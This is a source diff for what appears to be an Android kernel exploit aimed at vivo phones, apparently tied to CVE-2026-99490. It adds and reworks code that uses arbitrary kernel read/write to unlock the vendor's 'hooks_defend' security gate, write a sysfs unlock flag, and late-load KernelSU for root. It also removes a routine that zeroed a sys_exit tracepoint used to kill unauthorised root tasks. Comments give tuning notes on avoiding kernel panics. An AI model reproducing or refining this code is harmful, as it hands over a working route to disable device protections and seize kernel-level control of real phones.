@@ -15,9 +15,11 @@
  *   - Do NOT clear module_notify_list+0x40 on this kernel: 99235 notes show
  *     it causes an immediate panic.  PHLE/NHLE writes are intentionally not
  *     performed here.
- *   - vivo's vr module registers a sys_exit tracepoint that kills euid-0
- *     tasks originating from the app/shell context.  Neutralise it by writing
- *     __tracepoint_sys_exit.funcs (offset +0x48) to zero before late-load.
+ *   - __tracepoint_sys_exit.funcs is a 64-bit hot pointer.  It must NOT be
+ *     zeroed with two 32-bit subtracts (the intermediate pointer is wild and
+ *     every syscall exit panics).  The AwesomeHyper 6.12.58 successful
+ *     FinaSU late-load run left this pointer untouched and saw no watchdog
+ *     effect from shell-origin root; this implementation follows that route.
  *   - manager discovery, ksud path selection, private /proc/kallsyms view and
  *     ksud late-load follow the working CVE-2026-99490 PD2505 implementation.
  */
@@ -613,14 +615,34 @@ static int late_unlock_hooks_defend(uint64_t data, uint64_t slide,
                                     const struct sock_filter *filter,
                                     const int cpus[RECLAIM_CPU_COUNT])
 {
+    uint64_t attr = data + 0xb28ULL;
     uint64_t lock_addr = data + LATE_HOOKS_UNLOCKED_LOCK_OFF;
+    uint64_t name_ptr = 0, name_addrs[8], name_vals[8];
+    char name[65];
     uint32_t lock = 0;
     char rb[16];
     int err;
+    unsigned int i;
 
     if ((data >> 48) != 0xffffULL || (data & 0x7U) != 0) {
         sb_log("[*] late hooks_defend data pointer invalid: %#" PRIx64 "\n",
                data);
+        return -1;
+    }
+    if (kread_addrs(&attr, 1, &name_ptr) != 0 || !name_ptr) {
+        sb_log("[*] late unlocked attr name pointer kread failed\n");
+        return -1;
+    }
+    for (i = 0; i < 8U; i++)
+        name_addrs[i] = name_ptr + 8ULL * i;
+    if (kread_addrs(name_addrs, 8, name_vals) != 0) {
+        sb_log("[*] late unlocked attr name kread failed\n");
+        return -1;
+    }
+    memcpy(name, name_vals, 64);
+    name[64] = 0;
+    if (strcmp(name, "unlocked") != 0) {
+        sb_log("[*] hooks_defend unlocked attr mismatch: %s\n", name);
         return -1;
     }
     if (late_read_u32(lock_addr, &lock) != 0) {
@@ -635,6 +657,10 @@ static int late_unlock_hooks_defend(uint64_t data, uint64_t slide,
         sb_log("[*] late unlocked.lock write failed\n");
         return -1;
     }
+    if (late_read_u32(lock_addr, &lock) != 0 || lock != 0U) {
+        sb_log("[*] late unlocked.lock still set after write: %#x\n", lock);
+        return -1;
+    }
     err = late_write_file("/sys/kernel/bsp_security/unlocked", "1\n");
     if (err != 0) {
         sb_log("[*] late unlocked sysfs write failed err=%d\n", -err);
@@ -646,47 +672,6 @@ static int late_unlock_hooks_defend(uint64_t data, uint64_t slide,
         return -1;
     }
     sb_log("[+] vivo hooks_defend unlocked\n");
-    return 0;
-}
-
-static int late_zero_sys_exit_funcs(uint64_t slide,
-                                    const struct sock_filter *filter,
-                                    const int cpus[RECLAIM_CPU_COUNT])
-{
-    uint64_t addr = g_prof.sym_tracepoint_sys_exit + slide +
-                    g_prof.tracepoint_funcs_off;
-    uint64_t val = 0;
-    uint32_t lo, hi;
-
-    if (kread_addrs(&addr, 1, &val) != 0) {
-        sb_log("[*] late sys_exit.funcs kread failed\n");
-        return -1;
-    }
-    if (val == 0ULL) {
-        sb_log("[*] late sys_exit.funcs already zero\n");
-        return 0;
-    }
-    lo = (uint32_t)val;
-    hi = (uint32_t)(val >> 32);
-    sb_log("[*] late sys_exit.funcs@%#" PRIx64 "=%#" PRIx64 "\n", addr, val);
-    if (lo != 0U &&
-        !do_stage_b_write(slide, addr, lo, "sys_exit.funcs.lo", filter,
-                          cpus)) {
-        sb_log("[*] late sys_exit.funcs.lo write failed\n");
-        return -1;
-    }
-    if (hi != 0U &&
-        !do_stage_b_write(slide, addr + 4U, hi, "sys_exit.funcs.hi", filter,
-                          cpus)) {
-        sb_log("[*] late sys_exit.funcs.hi write failed\n");
-        return -1;
-    }
-    val = 0;
-    if (kread_addrs(&addr, 1, &val) != 0 || val != 0ULL) {
-        sb_log("[*] late sys_exit.funcs verify failed val=%#" PRIx64 "\n", val);
-        return -1;
-    }
-    sb_log("[+] vivo vr sys_exit probe neutralised\n");
     return 0;
 }
 
@@ -931,8 +916,6 @@ static int late_load_attempt(uint64_t slide, const struct sock_filter *filter,
     } else {
         sb_log("[*] hooks_defend absent; module gate unlock skipped\n");
     }
-    if (late_zero_sys_exit_funcs(slide, filter, cpus) != 0)
-        return -1;
     if (late_build_live_kallsyms(slide) != 0)
         return -1;
     if (late_setup_view_ns() != 0)
@@ -942,13 +925,22 @@ static int late_load_attempt(uint64_t slide, const struct sock_filter *filter,
         sb_log("[*] late-load failed: kernelsu not Live\n");
         return -1;
     }
-    usleep(200000);
-    late_ksu_post_init();
-    usleep(100000);
-    late_apply_policy_patch();
-    usleep(100000);
-    (void)late_zero_sys_exit_funcs(slide, filter, cpus);
-    late_maybe_restore_enforcing();
+    /* The upstream AwesomeHyper successful FinaSU run stopped at
+     * "kernelsu Live" and never touched __tracepoint_sys_exit.funcs.
+     * Post-init/policy work is optional until this minimal hand-off is
+     * validated on the target. */
+    {
+        const char *post = getenv("UAR_LATE_POST_INIT");
+
+        if (post && strcmp(post, "0") != 0) {
+            usleep(200000);
+            late_ksu_post_init();
+            usleep(100000);
+            late_apply_policy_patch();
+            usleep(100000);
+            late_maybe_restore_enforcing();
+        }
+    }
     sb_log("[+] late-load done: kernelsu Live manager=%s\n", g_late_mgr);
     return 0;
 }
